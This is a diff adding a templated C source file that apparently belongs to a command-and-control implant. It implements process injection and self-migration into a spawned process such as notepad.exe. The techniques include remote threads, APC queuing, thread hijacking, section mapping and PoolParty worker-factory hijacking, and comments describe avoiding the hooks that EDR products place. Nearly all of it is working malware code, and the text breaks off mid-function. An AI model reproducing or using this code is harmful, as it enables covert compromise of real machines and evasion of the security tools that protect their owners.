@@ -1,0 +1,1455 @@
+#include "mod_process_inject.h"
+#include "c2_cmd.h"
+#include "c2_exfil.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+#ifdef _WIN32
+#include <windows.h>
+#include <tlhelp32.h>
+#else
+#include <unistd.h>
+#include <sys/ptrace.h>
+#include <sys/wait.h>
+#include <sys/mman.h>
+#include <sys/user.h>
+#include <dirent.h>
+#include <signal.h>
+#include <fcntl.h>
+#include <errno.h>
+#endif
+
+{% set techniques = mod.techniques if mod.techniques else ['classic'] %}
+
+int mod_process_inject_init(void) { return 0; }
+void mod_process_inject_cleanup(void) {}
+
+/* ═══════════════════════════════════════════════════════════════
+   WINDOWS
+   ═══════════════════════════════════════════════════════════════ */
+#ifdef _WIN32
+
+#define MIGRATE_MUTEX_NAME "Global\\GRVK_{{ config.transport_key_hex[:16] }}"
+
+static int _already_migrated(void) {
+    HANDLE m = OpenMutexA(MUTEX_ALL_ACCESS, FALSE, MIGRATE_MUTEX_NAME);
+    if (m) { CloseHandle(m); return 1; }
+    char path[MAX_PATH];
+    GetModuleFileNameA(NULL, path, MAX_PATH);
+    const char *spawn = "{{ mod.spawn_process | default('notepad.exe') }}";
+    size_t slen = strlen(spawn);
+    size_t plen = strlen(path);
+    if (plen >= slen && _stricmp(path + plen - slen, spawn) == 0) return 1;
+    return 0;
+}
+
+static HANDLE _g_migrate_mutex = NULL;
+static void _mark_migrated(void) {
+    _g_migrate_mutex = CreateMutexA(NULL, FALSE, MIGRATE_MUTEX_NAME);
+}
+
+static unsigned char *_read_own_pe(DWORD *out_sz) {
+    char path[MAX_PATH];
+    GetModuleFileNameA(NULL, path, MAX_PATH);
+    HANDLE hFile = CreateFileA(path, GENERIC_READ, FILE_SHARE_READ,
+                               NULL, OPEN_EXISTING, 0, NULL);
+    if (hFile == INVALID_HANDLE_VALUE) return NULL;
+    DWORD sz = GetFileSize(hFile, NULL);
+    if (sz == 0 || sz == INVALID_FILE_SIZE) { CloseHandle(hFile); return NULL; }
+    unsigned char *buf = (unsigned char *)malloc(sz);
+    if (!buf) { CloseHandle(hFile); return NULL; }
+    DWORD rd;
+    ReadFile(hFile, buf, sz, &rd, NULL);
+    CloseHandle(hFile);
+    if (rd != sz) { free(buf); return NULL; }
+    *out_sz = sz;
+    return buf;
+}
+
+static unsigned char *_read_own_pe_mem(DWORD *out_sz) {
+    unsigned char *base = (unsigned char *)GetModuleHandle(NULL);
+    if (!base) return NULL;
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)base;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) return NULL;
+    IMAGE_NT_HEADERS *nt = (IMAGE_NT_HEADERS *)(base + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE) return NULL;
+    DWORD sz = nt->OptionalHeader.SizeOfImage;
+    unsigned char *buf = (unsigned char *)malloc(sz);
+    if (!buf) return NULL;
+    memcpy(buf, base, sz);
+    *out_sz = sz;
+    return buf;
+}
+
+static DWORD find_process(const char *name) {
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return 0;
+    PROCESSENTRY32 pe = { .dwSize = sizeof(pe) };
+    DWORD pid = 0;
+    if (Process32First(snap, &pe)) {
+        do {
+            if (_stricmp(pe.szExeFile, name) == 0) { pid = pe.th32ProcessID; break; }
+        } while (Process32Next(snap, &pe));
+    }
+    CloseHandle(snap);
+    return pid;
+}
+
+static DWORD find_thread_of_process(DWORD pid) {
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
+    if (snap == INVALID_HANDLE_VALUE) return 0;
+    THREADENTRY32 te = { .dwSize = sizeof(te) };
+    DWORD tid = 0;
+    if (Thread32First(snap, &te)) {
+        do {
+            if (te.th32OwnerProcessID == pid) { tid = te.th32ThreadID; break; }
+        } while (Thread32Next(snap, &te));
+    }
+    CloseHandle(snap);
+    return tid;
+}
+
+static const unsigned char _b64d[256] = {
+    ['A']=0,['B']=1,['C']=2,['D']=3,['E']=4,['F']=5,['G']=6,['H']=7,
+    ['I']=8,['J']=9,['K']=10,['L']=11,['M']=12,['N']=13,['O']=14,['P']=15,
+    ['Q']=16,['R']=17,['S']=18,['T']=19,['U']=20,['V']=21,['W']=22,['X']=23,
+    ['Y']=24,['Z']=25,['a']=26,['b']=27,['c']=28,['d']=29,['e']=30,['f']=31,
+    ['g']=32,['h']=33,['i']=34,['j']=35,['k']=36,['l']=37,['m']=38,['n']=39,
+    ['o']=40,['p']=41,['q']=42,['r']=43,['s']=44,['t']=45,['u']=46,['v']=47,
+    ['w']=48,['x']=49,['y']=50,['z']=51,['0']=52,['1']=53,['2']=54,['3']=55,
+    ['4']=56,['5']=57,['6']=58,['7']=59,['8']=60,['9']=61,['+']=62,['/']=63,
+};
+
+static unsigned char *b64_decode(const char *in, size_t *out_len) {
+    size_t ilen = strlen(in);
+    if (ilen == 0) return NULL;
+    size_t olen = (ilen / 4) * 3;
+    if (in[ilen - 1] == '=') olen--;
+    if (ilen > 1 && in[ilen - 2] == '=') olen--;
+    unsigned char *out = (unsigned char *)malloc(olen);
+    if (!out) return NULL;
+    size_t i = 0, j = 0;
+    while (i < ilen) {
+        unsigned int a = (i < ilen) ? _b64d[(unsigned char)in[i++]] : 0;
+        unsigned int b = (i < ilen) ? _b64d[(unsigned char)in[i++]] : 0;
+        unsigned int c = (i < ilen) ? _b64d[(unsigned char)in[i++]] : 0;
+        unsigned int d = (i < ilen) ? _b64d[(unsigned char)in[i++]] : 0;
+        unsigned int triple = (a << 18) | (b << 12) | (c << 6) | d;
+        if (j < olen) out[j++] = (triple >> 16) & 0xFF;
+        if (j < olen) out[j++] = (triple >> 8) & 0xFF;
+        if (j < olen) out[j++] = triple & 0xFF;
+    }
+    *out_len = olen;
+    return out;
+}
+
+static LPVOID write_remote(HANDLE hProc, const unsigned char *sc, size_t sc_sz) {
+    LPVOID remote = VirtualAllocEx(hProc, NULL, sc_sz,
+                                   MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!remote) return NULL;
+    SIZE_T written;
+    WriteProcessMemory(hProc, remote, sc, sc_sz, &written);
+    DWORD old;
+    VirtualProtectEx(hProc, remote, sc_sz, PAGE_EXECUTE_READ, &old);
+    return remote;
+}
+
+static unsigned char *_pe_rva_to_ptr(unsigned char *pe_buf, IMAGE_NT_HEADERS *nt_hdr, DWORD rva) {
+    IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt_hdr);
+    for (WORD i = 0; i < nt_hdr->FileHeader.NumberOfSections; i++) {
+        DWORD va  = sec[i].VirtualAddress;
+        DWORD raw = sec[i].PointerToRawData;
+        DWORD sz  = sec[i].SizeOfRawData ? sec[i].SizeOfRawData : sec[i].Misc.VirtualSize;
+        if (rva >= va && rva < va + sz)
+            return pe_buf + raw + (rva - va);
+    }
+    return pe_buf + rva;
+}
+
+static void _fixup_iat(HANDLE hProc, unsigned char *pe_buf,
+                        IMAGE_NT_HEADERS *nt_hdr, LPVOID remote_base) {
+    DWORD imp_rva = nt_hdr->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_IMPORT].VirtualAddress;
+    if (!imp_rva) return;
+    IMAGE_IMPORT_DESCRIPTOR *desc = (IMAGE_IMPORT_DESCRIPTOR *)_pe_rva_to_ptr(pe_buf, nt_hdr, imp_rva);
+    if (!desc) return;
+    SIZE_T wr;
+    for (; desc->Name; desc++) {
+        unsigned char *dname = _pe_rva_to_ptr(pe_buf, nt_hdr, desc->Name);
+        if (!dname) continue;
+        HMODULE hDll = GetModuleHandleA((char *)dname);
+        if (!hDll) hDll = LoadLibraryA((char *)dname);
+        if (!hDll) continue;
+        DWORD srva = desc->OriginalFirstThunk ? desc->OriginalFirstThunk : desc->FirstThunk;
+        IMAGE_THUNK_DATA *src = (IMAGE_THUNK_DATA *)_pe_rva_to_ptr(pe_buf, nt_hdr, srva);
+        if (!src) continue;
+        for (DWORD i = 0; src[i].u1.AddressOfData; i++) {
+            FARPROC fn = NULL;
+            if (IMAGE_SNAP_BY_ORDINAL(src[i].u1.Ordinal)) {
+                fn = GetProcAddress(hDll, (LPCSTR)IMAGE_ORDINAL(src[i].u1.Ordinal));
+            } else {
+                IMAGE_IMPORT_BY_NAME *ibn = (IMAGE_IMPORT_BY_NAME *)_pe_rva_to_ptr(
+                    pe_buf, nt_hdr, (DWORD)src[i].u1.AddressOfData);
+                if (ibn) fn = GetProcAddress(hDll, (char *)ibn->Name);
+            }
+            if (fn) {
+                ULONG_PTR fa = (ULONG_PTR)fn;
+                LPVOID riat = (LPVOID)((ULONG_PTR)remote_base + desc->FirstThunk + i * sizeof(IMAGE_THUNK_DATA));
+                WriteProcessMemory(hProc, riat, &fa, sizeof(fa), &wr);
+            }
+        }
+    }
+}
+
+static void _load_imports_remote(HANDLE hProc, unsigned char *pe_buf, IMAGE_NT_HEADERS *nt_hdr) {
+    HMODULE hK32 = GetModuleHandleA("kernel32.dll");
+    if (!hK32) return;
+    LPTHREAD_START_ROUTINE pLoadLib =
+        (LPTHREAD_START_ROUTINE)GetProcAddress(hK32, "LoadLibraryA");
+    if (!pLoadLib) return;
+    DWORD imp_rva = nt_hdr->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_IMPORT].VirtualAddress;
+    if (!imp_rva) return;
+    IMAGE_IMPORT_DESCRIPTOR *desc =
+        (IMAGE_IMPORT_DESCRIPTOR *)_pe_rva_to_ptr(pe_buf, nt_hdr, imp_rva);
+    if (!desc) return;
+    LPVOID rbuf = VirtualAllocEx(hProc, NULL, 256, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!rbuf) return;
+    SIZE_T wr;
+    for (; desc->Name; desc++) {
+        char *dllname = (char *)_pe_rva_to_ptr(pe_buf, nt_hdr, desc->Name);
+        if (!dllname) continue;
+        size_t len = strlen(dllname) + 1;
+        if (len > 256) continue;
+        WriteProcessMemory(hProc, rbuf, dllname, len, &wr);
+        HANDLE ht = CreateRemoteThread(hProc, NULL, 0, pLoadLib, rbuf, 0, NULL);
+        if (ht) { WaitForSingleObject(ht, 4000); CloseHandle(ht); }
+    }
+    VirtualFreeEx(hProc, rbuf, 0, MEM_RELEASE);
+}
+
+/* ── write own PE image to a remote process, return remote base (or NULL) ── */
+static LPVOID _write_pe_to_process(HANDLE hProc, unsigned char *pe, DWORD pe_sz,
+                                    IMAGE_NT_HEADERS *nt) {
+    LPVOID remote_base = VirtualAllocEx(hProc,
+        (PVOID)(ULONG_PTR)nt->OptionalHeader.ImageBase,
+        nt->OptionalHeader.SizeOfImage,
+        MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    if (!remote_base)
+        remote_base = VirtualAllocEx(hProc, NULL,
+            nt->OptionalHeader.SizeOfImage,
+            MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    if (!remote_base) return NULL;
+
+    SIZE_T written;
+    WriteProcessMemory(hProc, remote_base, pe, nt->OptionalHeader.SizeOfHeaders, &written);
+    IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt);
+    for (WORD i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+        if (sec[i].SizeOfRawData == 0) continue;
+        WriteProcessMemory(hProc,
+            (LPVOID)((ULONG_PTR)remote_base + sec[i].VirtualAddress),
+            pe + sec[i].PointerToRawData, sec[i].SizeOfRawData, &written);
+    }
+
+    if ((ULONG_PTR)remote_base != nt->OptionalHeader.ImageBase) {
+        ULONG_PTR delta = (ULONG_PTR)remote_base - nt->OptionalHeader.ImageBase;
+        DWORD reloc_rva = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].VirtualAddress;
+        DWORD reloc_sz  = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].Size;
+        if (reloc_rva && reloc_sz) {
+            unsigned char *reloc_buf = (unsigned char *)malloc(reloc_sz);
+            if (reloc_buf) {
+                ReadProcessMemory(hProc,
+                    (LPVOID)((ULONG_PTR)remote_base + reloc_rva),
+                    reloc_buf, reloc_sz, NULL);
+                DWORD offset = 0;
+                while (offset < reloc_sz) {
+                    IMAGE_BASE_RELOCATION *blk = (IMAGE_BASE_RELOCATION *)(reloc_buf + offset);
+                    if (blk->SizeOfBlock == 0) break;
+                    DWORD entries = (blk->SizeOfBlock - sizeof(IMAGE_BASE_RELOCATION)) / sizeof(WORD);
+                    WORD *entry = (WORD *)((unsigned char *)blk + sizeof(IMAGE_BASE_RELOCATION));
+                    for (DWORD e = 0; e < entries; e++) {
+                        WORD type = entry[e] >> 12;
+                        WORD off  = entry[e] & 0xFFF;
+                        if (type == 0) continue;
+                        ULONG_PTR pa = (ULONG_PTR)remote_base + blk->VirtualAddress + off;
+#ifdef _WIN64
+                        if (type == IMAGE_REL_BASED_DIR64) {
+                            ULONGLONG val;
+                            ReadProcessMemory(hProc, (PVOID)pa, &val, sizeof(val), NULL);
+                            val += delta;
+                            WriteProcessMemory(hProc, (PVOID)pa, &val, sizeof(val), &written);
+                        }
+#else
+                        if (type == IMAGE_REL_BASED_HIGHLOW) {
+                            DWORD val;
+                            ReadProcessMemory(hProc, (PVOID)pa, &val, sizeof(val), NULL);
+                            val += (DWORD)delta;
+                            WriteProcessMemory(hProc, (PVOID)pa, &val, sizeof(val), &written);
+                        }
+#endif
+                    }
+                    offset += blk->SizeOfBlock;
+                }
+                free(reloc_buf);
+            }
+        }
+    }
+
+    _load_imports_remote(hProc, pe, nt);
+    _fixup_iat(hProc, pe, nt, remote_base);
+    return remote_base;
+}
+
+
+/* ══════════════════════════════════════════════════════════════
+   Per-technique thread-starters — each compiled only if selected
+   All take (HANDLE hProc, LPVOID ep, DWORD pid) for uniformity.
+   ══════════════════════════════════════════════════════════════ */
+
+{% if 'classic' in techniques or 'hollow' in techniques %}
+static int _start_classic(HANDLE hProc, LPVOID ep, DWORD pid) {
+    (void)pid;
+    HANDLE ht = CreateRemoteThread(hProc, NULL, 0, (LPTHREAD_START_ROUTINE)ep, NULL, 0, NULL);
+    if (ht) { WaitForSingleObject(ht, 5000); CloseHandle(ht); return 0; }
+    return -1;
+}
+{% endif %}
+
+{% if 'ntcreatethread' in techniques %}
+typedef NTSTATUS (NTAPI *_pNtCTE)(
+    PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+static int _start_ntcreatethread(HANDLE hProc, LPVOID ep, DWORD pid) {
+    (void)pid;
+    _pNtCTE NtCTE = (_pNtCTE)GetProcAddress(GetModuleHandleA("ntdll.dll"), "NtCreateThreadEx");
+    if (!NtCTE) return -1;
+    HANDLE ht = NULL;
+    NTSTATUS st = NtCTE(&ht, THREAD_ALL_ACCESS, NULL, hProc, ep, NULL, 0, 0, 0, 0, NULL);
+    if (st == 0 && ht) { WaitForSingleObject(ht, 5000); CloseHandle(ht); return 0; }
+    return -1;
+}
+{% endif %}
+
+{% if 'apc_queue' in techniques %}
+static int _start_apc(HANDLE hProc, LPVOID ep, DWORD pid) {
+    (void)hProc;
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
+    int queued = 0;
+    if (snap != INVALID_HANDLE_VALUE) {
+        THREADENTRY32 te; te.dwSize = sizeof(te);
+        if (Thread32First(snap, &te)) {
+            do {
+                if (te.th32OwnerProcessID != pid) continue;
+                HANDLE ht = OpenThread(THREAD_SET_CONTEXT, FALSE, te.th32ThreadID);
+                if (ht) { if (QueueUserAPC((PAPCFUNC)ep, ht, 0)) queued++; CloseHandle(ht); }
+            } while (Thread32Next(snap, &te));
+        }
+        CloseHandle(snap);
+    }
+    return queued > 0 ? 0 : -1;
+}
+{% endif %}
+
+{% if 'thread_hijack' in techniques %}
+static int _start_hijack(HANDLE hProc, LPVOID ep, DWORD pid) {
+    DWORD tid = find_thread_of_process(pid);
+    if (!tid) return -1;
+    HANDLE ht = OpenThread(THREAD_SUSPEND_RESUME | THREAD_GET_CONTEXT | THREAD_SET_CONTEXT,
+                           FALSE, tid);
+    if (!ht) return -1;
+    SuspendThread(ht);
+    CONTEXT ctx; ctx.ContextFlags = CONTEXT_FULL;
+    GetThreadContext(ht, &ctx);
+#ifdef _WIN64
+    ctx.Rip = (DWORD64)(ULONG_PTR)ep;
+#else
+    ctx.Eip = (DWORD)(ULONG_PTR)ep;
+#endif
+    SetThreadContext(ht, &ctx);
+    ResumeThread(ht);
+    CloseHandle(ht);
+    return 0;
+}
+{% endif %}
+
+{% if 'callback' in techniques %}
+static int _start_callback(HANDLE hProc, LPVOID ep, DWORD pid) {
+    (void)pid;
+    HANDLE ht = CreateRemoteThread(hProc, NULL, 0, (LPTHREAD_START_ROUTINE)ep, NULL, 0, NULL);
+    if (!ht) {
+        typedef NTSTATUS (NTAPI *_pNtCTE2)(PHANDLE,ACCESS_MASK,PVOID,HANDLE,PVOID,PVOID,ULONG,SIZE_T,SIZE_T,SIZE_T,PVOID);
+        _pNtCTE2 NtCTE = (_pNtCTE2)GetProcAddress(GetModuleHandleA("ntdll.dll"), "NtCreateThreadEx");
+        if (NtCTE) NtCTE(&ht, THREAD_ALL_ACCESS, NULL, hProc, ep, NULL, 0, 0, 0, 0, NULL);
+    }
+    if (ht) { WaitForSingleObject(ht, 5000); CloseHandle(ht); return 0; }
+    return -1;
+}
+{% endif %}
+
+
+{% if 'special_apc' in techniques %}
+/* NtQueueApcThreadEx2 with QUEUE_USER_APC_FLAGS_SPECIAL_USER_APC (2).
+   A special user APC runs even when the thread is not alertable, and it never
+   goes through the kernel32 QueueUserAPC path that EDRs hook. */
+typedef NTSTATUS (NTAPI *_pNtQATE2)(HANDLE, HANDLE, ULONG, PVOID, PVOID, PVOID, PVOID);
+/* NtQueueApcThreadEx takes three APC arguments, not two. A short prototype
+   leaves the third one as garbage and the call fails with
+   STATUS_INVALID_PARAMETER. */
+typedef NTSTATUS (NTAPI *_pNtQATE)(HANDLE, HANDLE, PVOID, PVOID, PVOID, PVOID);
+static int _start_special_apc(HANDLE hProc, LPVOID ep, DWORD pid) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    _pNtQATE2 q = (_pNtQATE2)GetProcAddress(ntdll, "NtQueueApcThreadEx2");
+    /* Older Windows builds have no Ex2 export. Fall back to the alertable
+       APC so the technique still runs, just without the special flag. */
+    _pNtQATE q1 = (_pNtQATE)GetProcAddress(ntdll, "NtQueueApcThreadEx");
+    HANDLE snap;
+    int queued = 0, opened = 0;
+    (void)hProc;
+    if (!q && !q1) return -1;
+    snap = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
+    if (snap == INVALID_HANDLE_VALUE) return -2;
+    {
+        THREADENTRY32 te; te.dwSize = sizeof(te);
+        if (Thread32First(snap, &te)) {
+            do {
+                HANDLE ht;
+                if (te.th32OwnerProcessID != pid) continue;
+                ht = OpenThread(THREAD_SET_CONTEXT, FALSE, te.th32ThreadID);
+                if (!ht) continue;
+                opened++;
+                /* QUEUE_USER_APC_FLAGS_SPECIAL_USER_APC is 1. The value 2 is
+                   MEMORY_PRESSURE, which is rejected with a routine. */
+                if (q) { if (q(ht, NULL, 1, ep, NULL, NULL, NULL) == 0) queued++; }
+                else if (q1(ht, NULL, ep, NULL, NULL, NULL) == 0) queued++;
+                CloseHandle(ht);
+            } while (Thread32Next(snap, &te));
+        }
+    }
+    CloseHandle(snap);
+    if (queued > 0) return 0;
+    return opened > 0 ? -4 : -3;
+}
+{% endif %}
+
+{% if 'section_map' in techniques %}
+/*
+ * Section-map injection.
+ *
+ * The payload is written through a local view of a pagefile-backed section and
+ * then mapped a second time into the target. The target never sees
+ * VirtualAllocEx or WriteProcessMemory, and both views show the same bytes.
+ */
+typedef NTSTATUS (NTAPI *_pNtCsec)(PHANDLE, ACCESS_MASK, PVOID, PLARGE_INTEGER, ULONG, ULONG, HANDLE);
+typedef NTSTATUS (NTAPI *_pNtMapV)(HANDLE, HANDLE, PVOID*, ULONG_PTR, SIZE_T,
+                                   PLARGE_INTEGER, PSIZE_T, ULONG, ULONG, ULONG);
+typedef NTSTATUS (NTAPI *_pNtUnmapV)(HANDLE, PVOID);
+typedef NTSTATUS (NTAPI *_pNtCTE4)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID,
+                                   PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+
+static int _section_map_start(HANDLE hProc, const unsigned char *sc, SIZE_T sc_sz, DWORD pid) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    _pNtCsec  pCreate = (_pNtCsec) GetProcAddress(ntdll, "NtCreateSection");
+    _pNtMapV  pMap    = (_pNtMapV) GetProcAddress(ntdll, "NtMapViewOfSection");
+    _pNtUnmapV pUnmap = (_pNtUnmapV)GetProcAddress(ntdll, "NtUnmapViewOfSection");
+    _pNtCTE4  pCTE    = (_pNtCTE4) GetProcAddress(ntdll, "NtCreateThreadEx");
+    HANDLE hSec = NULL;
+    LARGE_INTEGER maxsz;
+    SIZE_T psz = (sc_sz + 0xFFF) & ~(SIZE_T)0xFFF;
+    PVOID local = NULL, remote = NULL;
+    SIZE_T view = 0, view2 = 0;
+    HANDLE ht = NULL;
+    int ok = -1;
+
+    (void)pid;
+    if (!pCreate || !pMap || !pCTE) return -1;
+    maxsz.QuadPart = (LONGLONG)psz;
+
+    /* The section must allow execute views, or the remote PAGE_EXECUTE_READWRITE
+       map fails with STATUS_INVALID_PAGE_PROTECTION. */
+    if (pCreate(&hSec, 0x000F001F /* SECTION_ALL_ACCESS */, NULL, &maxsz,
+                PAGE_EXECUTE_READWRITE, 0x8000000 /* SEC_COMMIT */, NULL) != 0 || !hSec)
+        return -2;
+
+    if (pMap(hSec, GetCurrentProcess(), &local, 0, 0, NULL, &view,
+             2 /* ViewUnmap */, 0, PAGE_READWRITE) != 0 || !local) {
+        CloseHandle(hSec);
+        return -3;
+    }
+    memcpy(local, sc, sc_sz);
+
+    if (pMap(hSec, hProc, &remote, 0, 0, NULL, &view2,
+             2, 0, PAGE_EXECUTE_READWRITE) != 0 || !remote) {
+        if (pUnmap) pUnmap(GetCurrentProcess(), local);
+        CloseHandle(hSec);
+        return -4;
+    }
+
+    if (pCTE(&ht, THREAD_ALL_ACCESS, NULL, hProc, remote, NULL, 0, 0, 0, 0, NULL) == 0 && ht) {
+        WaitForSingleObject(ht, 5000);
+        CloseHandle(ht);
+        ok = 0;
+    } else {
+        ok = -5;
+    }
+
+    /* The remote view must stay: the running thread executes from it. */
+    if (pUnmap) pUnmap(GetCurrentProcess(), local);
+    CloseHandle(hSec);
+    return ok;
+}
+{% endif %}
+
+{% if 'poolparty' in techniques %}
+typedef NTSTATUS (NTAPI *_pNtCreateWorkerFactory)(PHANDLE, ACCESS_MASK, PVOID, HANDLE,
+                                                  HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T);
+typedef NTSTATUS (NTAPI *_pNtSetInformationWorkerFactory)(HANDLE, ULONG, PVOID, ULONG);
+typedef NTSTATUS (NTAPI *_pNtQueryInformationWorkerFactory)(HANDLE, ULONG, PVOID, ULONG, PULONG);
+typedef NTSTATUS (NTAPI *_pNtQueryInformationProcess)(HANDLE, ULONG, PVOID, ULONG, PULONG);
+typedef struct {
+    HANDLE HandleValue;
+    ULONG_PTR HandleCount;
+    ULONG_PTR PointerCount;
+    ULONG GrantedAccess;
+    ULONG ObjectTypeIndex;
+    ULONG HandleAttributes;
+    ULONG Reserved;
+} _PHT_ENTRY;
+typedef struct {
+    LARGE_INTEGER Timeout;
+    LARGE_INTEGER RetryTimeout;
+    LARGE_INTEGER IdleTimeout;
+    BOOLEAN Paused;
+    BOOLEAN TimerSet;
+    BOOLEAN QueuedToExWorker;
+    BOOLEAN MayCreate;
+    BOOLEAN CreateInProgress;
+    BOOLEAN InsertedIntoQueue;
+    BOOLEAN Shutdown;
+    ULONG BindingCount;
+    ULONG ThreadMinimum;
+    ULONG ThreadMaximum;
+    ULONG PendingWorkerCount;
+    ULONG WaitingWorkerCount;
+    ULONG TotalWorkerCount;
+    ULONG ReleaseCount;
+    LONGLONG InfiniteWaitGoal;
+    PVOID StartRoutine;
+    PVOID StartParameter;
+    HANDLE ProcessId;
+    SIZE_T StackReserve;
+    SIZE_T StackCommit;
+    NTSTATUS LastThreadCreationStatus;
+} _WFB;
+#define _WF_ALL_ACCESS     0x000F003F
+#define _WF_THREAD_MINIMUM 4
+#define _WF_THREAD_MAXIMUM 5
+static void _poolparty_noop(void) {}
+
+static int _start_poolparty(HANDLE hProc, LPVOID ep, DWORD pid) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    if (!ntdll) return -1;
+    _pNtCreateWorkerFactory pCreate =
+        (_pNtCreateWorkerFactory)GetProcAddress(ntdll, "NtCreateWorkerFactory");
+    _pNtSetInformationWorkerFactory pSet =
+        (_pNtSetInformationWorkerFactory)GetProcAddress(ntdll, "NtSetInformationWorkerFactory");
+    _pNtQueryInformationWorkerFactory pQueryWF =
+        (_pNtQueryInformationWorkerFactory)GetProcAddress(ntdll, "NtQueryInformationWorkerFactory");
+    _pNtQueryInformationProcess pQueryPI =
+        (_pNtQueryInformationProcess)GetProcAddress(ntdll, "NtQueryInformationProcess");
+    if (!pCreate || !pSet || !pQueryWF || !pQueryPI) return -1;
+
+    HANDLE hIocp = CreateIoCompletionPort(INVALID_HANDLE_VALUE, NULL, 0, 0);
+    if (!hIocp) return -2;
+
+    HANDLE hLocal = NULL;
+    NTSTATUS st = pCreate(&hLocal, _WF_ALL_ACCESS, NULL, hIocp, GetCurrentProcess(),
+                          (PVOID)_poolparty_noop, NULL, 1, 0, 0);
+    if (st != 0 || !hLocal) {
+        CloseHandle(hIocp);
+        return (int)st;
+    }
+
+    ULONG need = 0;
+    pQueryPI(GetCurrentProcess(), 51, NULL, 0, &need);
+    ULONG cap = need + 65536;
+    BYTE *buf = (BYTE *)malloc(cap);
+    if (!buf) { CloseHandle(hLocal); CloseHandle(hIocp); return -3; }
+    ULONG rl = 0;
+    st = pQueryPI(GetCurrentProcess(), 51, buf, cap, &rl);
+    ULONG type_idx = 0;
+    if (st == 0) {
+        ULONG_PTR n = *(ULONG_PTR *)buf;
+        BYTE *entries = buf + 2 * sizeof(ULONG_PTR);
+        for (ULONG_PTR i = 0; i < n; i++) {
+            _PHT_ENTRY *e = (_PHT_ENTRY *)(entries + i * sizeof(_PHT_ENTRY));
+            if (e->HandleValue == hLocal) { type_idx = e->ObjectTypeIndex; break; }
+        }
+    }
+    free(buf);
+    CloseHandle(hLocal);
+    if (!type_idx) { CloseHandle(hIocp); return -4; }
+
+    need = 0;
+    pQueryPI(hProc, 51, NULL, 0, &need);
+    cap = need + 65536;
+    buf = (BYTE *)malloc(cap);
+    if (!buf) { CloseHandle(hIocp); return -5; }
+    rl = 0;
+    st = pQueryPI(hProc, 51, buf, cap, &rl);
+    if (st != 0) { free(buf); CloseHandle(hIocp); return (int)st; }
+
+    ULONG_PTR n = *(ULONG_PTR *)buf;
+    BYTE *entries = buf + 2 * sizeof(ULONG_PTR);
+    HANDLE hWF = NULL, hFallback = NULL;
+    _WFB info, fallback;
+    ZeroMemory(&info, sizeof(info));
+    ZeroMemory(&fallback, sizeof(fallback));
+    for (ULONG_PTR i = 0; i < n; i++) {
+        _PHT_ENTRY *e = (_PHT_ENTRY *)(entries + i * sizeof(_PHT_ENTRY));
+        if (e->ObjectTypeIndex != type_idx) continue;
+        HANDLE dup = NULL;
+        if (!DuplicateHandle(hProc, e->HandleValue, GetCurrentProcess(),
+                             &dup, 0, FALSE, DUPLICATE_SAME_ACCESS))
+            continue;
+        _WFB cand;
+        ZeroMemory(&cand, sizeof(cand));
+        if (pQueryWF(dup, 7, &cand, sizeof(cand), NULL) == 0 && cand.StartRoutine) {
+            if (cand.ThreadMaximum == 0 || cand.TotalWorkerCount < cand.ThreadMaximum) {
+                hWF = dup;
+                info = cand;
+                break;
+            }
+            if (!hFallback) { hFallback = dup; fallback = cand; }
+            else CloseHandle(dup);
+        } else {
+            CloseHandle(dup);
+        }
+    }
+    if (!hWF && hFallback) { hWF = hFallback; info = fallback; }
+    else if (hFallback) CloseHandle(hFallback);
+    free(buf);
+    CloseHandle(hIocp);
+    if (!hWF) return -6;
+
+#ifdef _WIN64
+    unsigned char jmp[12] = { 0x48, 0xB8, 0, 0, 0, 0, 0, 0, 0, 0, 0xFF, 0xE0 };
+    ULONGLONG dest = (ULONGLONG)(ULONG_PTR)ep;
+    memcpy(jmp + 2, &dest, 8);
+    SIZE_T jlen = sizeof(jmp);
+#else
+    unsigned char jmp[7] = { 0xB8, 0, 0, 0, 0, 0xFF, 0xE0 };
+    DWORD dest = (DWORD)(ULONG_PTR)ep;
+    memcpy(jmp + 1, &dest, 4);
+    SIZE_T jlen = sizeof(jmp);
+#endif
+    DWORD old = 0;
+    if (!VirtualProtectEx(hProc, info.StartRoutine, jlen, PAGE_EXECUTE_READWRITE, &old)) {
+        CloseHandle(hWF);
+        return -7;
+    }
+    SIZE_T wr = 0;
+    if (!WriteProcessMemory(hProc, info.StartRoutine, jmp, jlen, &wr) || wr != jlen) {
+        CloseHandle(hWF);
+        return -8;
+    }
+    FlushInstructionCache(hProc, info.StartRoutine, jlen);
+    ULONG min = info.TotalWorkerCount + 1;
+    if (info.ThreadMaximum > 0 && min > info.ThreadMaximum)
+        pSet(hWF, _WF_THREAD_MAXIMUM, &min, sizeof(min));
+    NTSTATUS sst = pSet(hWF, _WF_THREAD_MINIMUM, &min, sizeof(min));
